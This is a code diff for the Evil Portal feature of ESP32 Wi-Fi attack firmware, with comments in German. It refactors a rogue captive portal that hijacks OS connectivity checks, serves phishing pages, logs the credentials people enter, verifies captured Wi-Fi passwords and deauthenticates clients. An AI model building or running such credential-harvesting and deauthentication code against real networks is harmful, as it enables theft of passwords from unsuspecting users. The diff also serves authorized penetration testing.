@@ -7,8 +7,11 @@
 #include "core/wifi/webInterface.h"
 #include "core/wifi/wifi_common.h"
 #include "esp_wifi.h"
+#include "esp_heap_caps.h"
 #include "wifi_atks.h"
 #include <new>
+
+extern bool ultraStopping(); // Liri: nav stop / BOOT 2 s -> laufendes Tool sauber beenden
 
 static DNSServer &sharedEvilPortalDnsServer() {
     static DNSServer server;
@@ -33,32 +36,6 @@ EvilPortal::EvilPortal(
 }
 
 EvilPortal::~EvilPortal() {}
-
-void EvilPortal::CaptiveRequestHandler::handleRequest(AsyncWebServerRequest *request) {
-    AsyncResponseStream *response = request->beginResponseStream("text/html");
-    String url = request->url();
-    if (url == "/") _portal->portalController(request);
-    else if (url == "/post") _portal->credsController(request);
-    else if (
-        url == bruceConfig.evilPortalEndpoints.getCredsEndpoint &&
-        bruceConfig.evilPortalEndpoints.allowGetCreds
-    )
-        request->send(200, "text/html", _portal->creds_GET());
-    else if (
-        url == bruceConfig.evilPortalEndpoints.setSsidEndpoint && bruceConfig.evilPortalEndpoints.allowSetSsid
-    ) {
-        if (request->hasArg("ssid")) {
-            _portal->apName = request->arg("ssid").c_str();
-            request->send(200, "text/html", _portal->ssid_POST());
-            _portal->_pendingWifiRestart = true;
-        } else {
-            request->send(200, "text/html", _portal->ssid_GET());
-        }
-    } else {
-        if (request->args() > 0) _portal->credsController(request);
-        else _portal->portalController(request);
-    }
-}
 
 bool EvilPortal::setup() {
     if (apGateway == IPAddress((uint32_t)0)) {
@@ -128,163 +105,154 @@ void EvilPortal::beginAP() {
         drawMainBorderWithTitle("EVIL PORTAL");
         displayTextLine("Starting...");
     }
+
+    // 23.12.2026: leerer Name -> softAP('') scheitert = kein AP. Default wie autoMode.
+    if (apName.isEmpty()) apName = "Free Wifi";
+
+    // Diagnose: loggt, sobald der DHCP einem Client eine IP zuweist (einmal registrieren).
+    static bool ipLogRegistered = false;
+    if (!ipLogRegistered) {
+        WiFi.onEvent(
+            [](WiFiEvent_t ev, WiFiEventInfo_t info) {
+                Serial.println(
+                    "[PORTAL] DHCP -> Client IP " +
+                    IPAddress(info.wifi_ap_staipassigned.ip.addr).toString()
+                );
+            },
+            ARDUINO_EVENT_WIFI_AP_STAIPASSIGNED
+        );
+        ipLogRegistered = true;
+    }
+
+    WiFi.persistent(false);
+
+    // AP vor dem Start sauber neu aufsetzen: alten AP + Clients abreissen, damit softAP mit
+    // frischem netif startet (der Port 80 wird beim synchronen WebServer ueber stop()/SO_REUSEADDR
+    // ohnehin sofort frei, Weg 2).
+    WiFi.softAPdisconnect(true);
+    WiFi.mode(WIFI_OFF);
+    vTaskDelay(200 / portTICK_PERIOD_MS);
+
     if (_verifyPwd) WiFi.mode(WIFI_MODE_APSTA);
     else WiFi.mode(WIFI_MODE_AP);
 
-    if (!WiFi.softAPConfig(apGateway, apGateway, IPAddress(255, 255, 255, 0))) {
-        Serial.println("[PORTAL] softAPConfig failed");
-    }
-    if (!WiFi.softAP(apName, emptyString, _channel)) {
-        Serial.printf("[PORTAL] softAP failed for SSID '%s' on ch%d\n", apName.c_str(), _channel);
-    }
+    bool cfgOk = WiFi.softAPConfig(apGateway, apGateway, IPAddress(255, 255, 255, 0));
+    if (!cfgOk) Serial.println("[PORTAL] softAPConfig failed");
+    // gleiche Signatur wie der funktionierende _setupAP (hidden 0, max 4 Clients, FTM aus)
+    bool apOk = WiFi.softAP(apName, emptyString, _channel, 0, 4, false);
+    if (!apOk) Serial.printf("[PORTAL] softAP failed for SSID '%s' on ch%d\n", apName.c_str(), _channel);
     wifiConnected = true;
 
-    int tmp = millis();
-    while (millis() - tmp < 3000) yield();
+    Serial.printf(
+        "[PORTAL] cfg=%d ap=%d ssid='%s' ch=%d ip=%s heap=%u\n", cfgOk, apOk, apName.c_str(), _channel,
+        WiFi.softAPIP().toString().c_str(), (unsigned)heap_caps_get_free_size(MALLOC_CAP_INTERNAL)
+    );
 
+    // Routen + DNS SOFORT (kein Blindfenster; sonst fragt das Handy ins Leere und meldet
+    // "kein Internet", obwohl der AP steht).
     setupRoutes();
     dnsServer->start(53, "*", WiFi.softAPIP());
+
+    // Weg 2: synchroner Start. NetworkServer::begin() setzt SO_REUSEADDR -> bind klappt auch,
+    // wenn eine alte Handy-Verbindung noch in TIME_WAIT haengt (kein ERR_USE/-8 mehr).
     webServer.begin();
+    bool httpOk = webServer.isListening();
+    Serial.printf(
+        "[PORTAL] HTTP %s listen=%d heap=%u\n", httpOk ? "LISTEN" : "FAILED", (int)httpOk,
+        (unsigned)heap_caps_get_free_size(MALLOC_CAP_INTERNAL)
+    );
+    if (!httpOk && !_backgroundMode) {
+        displayError("Portal tot: RAM knapp. Beenden, kurz warten, neu starten.", true);
+    }
 }
 
 void EvilPortal::setupRoutes() {
-    webServer.on("/generate_204", HTTP_GET, [this](AsyncWebServerRequest *request) {
-        AsyncWebServerResponse *response = request->beginResponse(302);
-        response->addHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
-        request->send(response);
-    });
+    // Alle Connectivity-Checks -> 302 auf die Portalseite (loest den Captive-Popup aus).
+    auto redirectToPortal = [this]() {
+        webServer.sendHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
+        webServer.send(302, "text/plain", "");
+    };
 
-    webServer.on("/gen_204", HTTP_GET, [this](AsyncWebServerRequest *request) {
-        AsyncWebServerResponse *response = request->beginResponse(302);
-        response->addHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
-        request->send(response);
-    });
+    static const char *const kRedirectPaths[] = {
+        "/generate_204",
+        "/gen_204",
+        "/library/test/success.html",
+        "/ncsi.txt",
+        "/connecttest.txt",
+        "/redirect",
+        "/success.txt",
+        "/canonical.html",
+        "/fwlink",
+        "/detectportal.firefox.com/success.txt",
+        "/client.msftconnecttest.com/redirect",
+    };
+    for (const char *p : kRedirectPaths) webServer.on(p, HTTP_GET, redirectToPortal);
 
-    webServer.on("/hotspot-detect.html", HTTP_GET, [this](AsyncWebServerRequest *request) {
-        request->send(
-            200,
-            "text/html",
+    // iOS erwartet auf /hotspot-detect.html eine Seite (kein "Success") -> Meta-Refresh.
+    webServer.on("/hotspot-detect.html", HTTP_GET, [this]() {
+        webServer.send(
+            200, "text/html",
             "<html><head><meta http-equiv=\"refresh\" content=\"0;url=http://" + WiFi.softAPIP().toString() +
                 "\"></head><body></body></html>"
         );
     });
 
-    webServer.on("/library/test/success.html", HTTP_GET, [this](AsyncWebServerRequest *request) {
-        AsyncWebServerResponse *response = request->beginResponse(302);
-        response->addHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
-        request->send(response);
-    });
-
-    webServer.on("/ncsi.txt", HTTP_GET, [this](AsyncWebServerRequest *request) {
-        AsyncWebServerResponse *response = request->beginResponse(302);
-        response->addHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
-        request->send(response);
-    });
-
-    webServer.on("/connecttest.txt", HTTP_GET, [this](AsyncWebServerRequest *request) {
-        AsyncWebServerResponse *response = request->beginResponse(302);
-        response->addHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
-        request->send(response);
-    });
-
-    webServer.on("/redirect", HTTP_GET, [this](AsyncWebServerRequest *request) {
-        AsyncWebServerResponse *response = request->beginResponse(302);
-        response->addHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
-        request->send(response);
-    });
-
-    webServer.on("/success.txt", HTTP_GET, [this](AsyncWebServerRequest *request) {
-        AsyncWebServerResponse *response = request->beginResponse(302);
-        response->addHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
-        request->send(response);
-    });
-
-    webServer.on("/canonical.html", HTTP_GET, [this](AsyncWebServerRequest *request) {
-        AsyncWebServerResponse *response = request->beginResponse(302);
-        response->addHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
-        request->send(response);
-    });
-
-    webServer.on("/fwlink", HTTP_GET, [this](AsyncWebServerRequest *request) {
-        AsyncWebServerResponse *response = request->beginResponse(302);
-        response->addHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
-        request->send(response);
-    });
-
-    webServer.on("/detectportal.firefox.com/success.txt", HTTP_GET, [this](AsyncWebServerRequest *request) {
-        AsyncWebServerResponse *response = request->beginResponse(302);
-        response->addHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
-        request->send(response);
-    });
-
-    webServer.on("/client.msftconnecttest.com/redirect", HTTP_GET, [this](AsyncWebServerRequest *request) {
-        AsyncWebServerResponse *response = request->beginResponse(302);
-        response->addHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
-        request->send(response);
-    });
-
-    webServer.on("/", [this](AsyncWebServerRequest *request) { portalController(request); });
-    webServer.on("/post", [this](AsyncWebServerRequest *request) { credsController(request); });
+    webServer.on("/", [this]() { portalController(); });
+    webServer.on("/post", [this]() { credsController(); });
 
     if (bruceConfig.evilPortalEndpoints.allowGetCreds) {
-        webServer.on(
-            bruceConfig.evilPortalEndpoints.getCredsEndpoint.c_str(),
-            [this](AsyncWebServerRequest *request) { request->send(200, "text/html", creds_GET()); }
-        );
+        webServer.on(bruceConfig.evilPortalEndpoints.getCredsEndpoint.c_str(), [this]() {
+            webServer.send(200, "text/html", creds_GET());
+        });
     }
     if (bruceConfig.evilPortalEndpoints.allowSetSsid) {
-        webServer.on(
-            bruceConfig.evilPortalEndpoints.setSsidEndpoint.c_str(), [this](AsyncWebServerRequest *request) {
-                if (request->hasArg("ssid")) {
-                    apName = request->arg("ssid").c_str();
-                    request->send(200, "text/html", ssid_POST());
-                    _pendingWifiRestart = true;
-                } else {
-                    request->send(200, "text/html", ssid_GET());
-                }
+        webServer.on(bruceConfig.evilPortalEndpoints.setSsidEndpoint.c_str(), [this]() {
+            if (webServer.hasArg("ssid")) {
+                apName = webServer.arg("ssid").c_str();
+                webServer.send(200, "text/html", ssid_POST());
+                _pendingWifiRestart = true;
+            } else {
+                webServer.send(200, "text/html", ssid_GET());
             }
-        );
+        });
     }
 
-    webServer.onNotFound([this](AsyncWebServerRequest *request) {
-        String url = request->url();
+    // Alles Uebrige: Connectivity-Checks umleiten, sonst je nach Args Creds/Portal (captive-all).
+    webServer.onNotFound([this]() {
+        String url = webServer.uri();
         if (url.indexOf("detectportal") != -1 || url.indexOf("connecttest") != -1 ||
             url.indexOf("success") != -1 || url.indexOf("generate") != -1 ||
             url.indexOf("msftconnecttest") != -1 || url.indexOf("clients3.google.com") != -1 ||
             url.indexOf("ncsi") != -1 || url.indexOf("nmcheck") != -1 || url.indexOf("gnome") != -1 ||
             url.indexOf("ubuntu") != -1 || url.indexOf("canonical") != -1 ||
             url.indexOf("networkcheck") != -1 || url.indexOf("hotspot") != -1) {
-            AsyncWebServerResponse *response = request->beginResponse(302);
-            response->addHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
-            request->send(response);
-        } else if (request->args() > 0) {
-            credsController(request);
+            webServer.sendHeader("Location", "http://" + WiFi.softAPIP().toString() + "/");
+            webServer.send(302, "text/plain", "");
+        } else if (webServer.args() > 0) {
+            credsController();
         } else {
-            portalController(request);
+            portalController();
         }
     });
-
-    // Low RAM after other WiFi features: skip the captive handler instead of aborting
-    _captiveHandler = new (std::nothrow) CaptiveRequestHandler(this);
-    if (_captiveHandler != nullptr) {
-        webServer.addHandler(_captiveHandler).setFilter(ON_AP_FILTER);
-    } else {
-        Serial.println("[EvilPortal] Low RAM: captive handler skipped");
-    }
 }
 
 void EvilPortal::restartWiFi(bool reset) {
-    webServer.end();
+    webServer.stop(); // Weg 2: synchron -> Port 80 sofort frei
     dnsServer->stop();
     vTaskDelay(100 / portTICK_PERIOD_MS);
 
-    _captiveHandler = nullptr;
-
     wifiDisconnect();
-    WiFi.softAP(apName, emptyString, _channel);
+    WiFi.softAPdisconnect(true);
+    WiFi.mode(WIFI_OFF);
+    vTaskDelay(200 / portTICK_PERIOD_MS);
+    if (_verifyPwd) WiFi.mode(WIFI_MODE_APSTA);
+    else WiFi.mode(WIFI_MODE_AP);
+    WiFi.softAPConfig(apGateway, apGateway, IPAddress(255, 255, 255, 0));
+    WiFi.softAP(apName, emptyString, _channel, 0, 4, false);
     vTaskDelay(100 / portTICK_PERIOD_MS);
 
-    setupRoutes();
+    // Weg 2: Routen bleiben am WebServer registriert (unabhaengig vom Socket) -> NICHT erneut
+    // setupRoutes() aufrufen, sonst doppelte Handler = Leck bei jedem SSID-Wechsel.
     dnsServer->start(53, "*", WiFi.softAPIP());
     webServer.begin();
 
@@ -300,7 +268,9 @@ void EvilPortal::loop() {
     bool shouldRedraw = true;
     bool exitPortal = false;
 
-    while (true) {
+    while (!exitPortal) {
+        if (ultraStopping()) break; // Liri: nav stop / BOOT 2 s -> sauber beenden
+
         if (_pendingWifiRestart) {
             _pendingWifiRestart = false;
             restartWiFi();
@@ -312,6 +282,7 @@ void EvilPortal::loop() {
             shouldRedraw = false;
         }
 
+        webServer.handleClient(); // Weg 2: synchroner Server muss gepumpt werden
         dnsServer->processNextRequest();
 
         if (!isDeauthHeld && (millis() - lastDeauthTime) > 250 && _deauth) {
@@ -349,24 +320,6 @@ void EvilPortal::loop() {
             };
 
             loopOptions(options);
-            if (exitPortal) {
-                displayTextLine("Shutting down...");
-                vTaskDelay(100 / portTICK_PERIOD_MS);
-
-                webServer.end();
-                vTaskDelay(200 / portTICK_PERIOD_MS);
-
-                dnsServer->stop();
-                vTaskDelay(100 / portTICK_PERIOD_MS);
-
-                WiFi.mode(_originalWifiMode);
-                vTaskDelay(100 / portTICK_PERIOD_MS);
-
-                wifiDisconnect();
-                vTaskDelay(100 / portTICK_PERIOD_MS);
-
-                return;
-            }
             shouldRedraw = true;
         }
 
@@ -375,6 +328,18 @@ void EvilPortal::loop() {
             verifyPass = false;
         }
     }
+
+    // Weg 2: einheitlicher, synchroner Shutdown (Port 80 wird sofort frei).
+    displayTextLine("Shutting down...");
+    vTaskDelay(100 / portTICK_PERIOD_MS);
+    webServer.stop();
+    vTaskDelay(100 / portTICK_PERIOD_MS);
+    dnsServer->stop();
+    vTaskDelay(100 / portTICK_PERIOD_MS);
+    WiFi.mode(_originalWifiMode);
+    vTaskDelay(100 / portTICK_PERIOD_MS);
+    wifiDisconnect();
+    vTaskDelay(100 / portTICK_PERIOD_MS);
 }
 
 void EvilPortal::processRequests() {
@@ -383,6 +348,7 @@ void EvilPortal::processRequests() {
         _pendingWifiRestart = false;
         restartWiFi();
     }
+    webServer.handleClient(); // Weg 2: synchroner Server muss auch im Hintergrund gepumpt werden
     dnsServer->processNextRequest();
     if (totalCapturedCredentials != (previousTotalCapturedCredentials + 1)) {
         previousTotalCapturedCredentials = totalCapturedCredentials - 1;
@@ -456,7 +422,7 @@ void EvilPortal::drawScreen() {
     }
     padprintln("");
 
-    padprintln("Captive Portal: ACTIVE");
+    padprintln(webServer.isListening() ? "Captive Portal: ACTIVE" : "Captive Portal: DEAD - neu starten");
     padprintln("Notifications: ENABLED");
 
     if (!_verifyPwd) {
@@ -501,7 +467,8 @@ void EvilPortal::printDeauthStatus() {
 
 void EvilPortal::loadCustomHtml() {
     getFsStorage(fsHtmlFile);
-    htmlFileName = loopSD(*fsHtmlFile, true, "HTML", "/");
+    // 23.12.2026 user: Vorlagen liegen in /PortalTemplates (wie Karma) -> Auswahl startet dort, sonst «/».
+    htmlFileName = loopSD(*fsHtmlFile, true, "HTML", fsHtmlFile->exists("/PortalTemplates") ? "/PortalTemplates" : "/");
     String fileBaseName =
         htmlFileName.substring(htmlFileName.lastIndexOf("/") + 1, htmlFileName.length() - 5);
     fileBaseName.toLowerCase();
@@ -663,38 +630,46 @@ void EvilPortal::loadDefaultHtml() {
     isDefaultHtml = true;
 }
 
-void EvilPortal::portalController(AsyncWebServerRequest *request) {
+void EvilPortal::portalController() {
     String apIp = WiFi.softAPIP().toString();
-    String host = request->host();
+    String host = webServer.hostHeader();
     if (host.length() && host != apIp) {
-        AsyncWebServerResponse *response = request->beginResponse(302);
-        response->addHeader("Location", "http://" + apIp + "/");
-        request->send(response);
+        webServer.sendHeader("Location", "http://" + apIp + "/");
+        webServer.send(302, "text/plain", "");
         return;
     }
     recordPageView();
-    if (isDefaultHtml) request->send(200, "text/html", htmlPage);
-    else { request->send(*fsHtmlFile, htmlFileName, "text/html"); }
+    if (isDefaultHtml) {
+        webServer.send(200, "text/html", htmlPage);
+    } else {
+        File htmlFile = fsHtmlFile->open(htmlFileName, FILE_READ);
+        if (htmlFile) {
+            webServer.streamFile(htmlFile, "text/html");
+            htmlFile.close();
+        } else {
+            webServer.send(200, "text/html", "<html><body>Bitte neu laden.</body></html>");
+        }
+    }
 }
 
-void EvilPortal::credsController(AsyncWebServerRequest *request) {
+void EvilPortal::credsController() {
     String htmlResponse = "<li>";
     String passwordValue = "";
     String csvLine = "";
     String key;
     lastCred = "";
 
-    for (int i = 0; i < request->args(); i++) {
-        key = request->argName(i);
+    for (int i = 0; i < webServer.args(); i++) {
+        key = webServer.argName(i);
 
         if (key == "q" || key.startsWith("cup2") || key.startsWith("plain") || key == "P1" || key == "P2" ||
             key == "P3" || key == "P4") {
             continue;
         }
 
-        if (key == "password" && _verifyPwd) { passwordValue = request->arg(i); }
+        if (key == "password" && _verifyPwd) { passwordValue = webServer.arg(i); }
 
-        String valueBuffer = request->arg(i);
+        String valueBuffer = webServer.arg(i);
 
         if (key == "password") {
             char blank = '*';
@@ -720,7 +695,7 @@ void EvilPortal::credsController(AsyncWebServerRequest *request) {
     htmlResponse += "</li>\n";
 
     if (_verifyPwd && passwordValue != "") {
-        request->send(200, "text/html", wifiLoadPage());
+        webServer.send(200, "text/html", wifiLoadPage());
         bool isCorrect = verifyCreds(apName, passwordValue);
         if (isCorrect) {
             lastCred += "valid: true\nStopping server...";
@@ -735,11 +710,11 @@ void EvilPortal::credsController(AsyncWebServerRequest *request) {
         } else {
             lastCred += "valid: false";
             saveToCSV(csvLine + ", valid: false", true);
-            portalController(request);
+            // Weg 2: Antwort (wifiLoadPage) wurde schon gesendet -> nicht erneut senden.
         }
     } else {
         saveToCSV(csvLine);
-        request->send(200, "text/html", wifiLoadPage());
+        webServer.send(200, "text/html", wifiLoadPage());
     }
 
     capturedCredentialsHtml = htmlResponse + capturedCredentialsHtml;
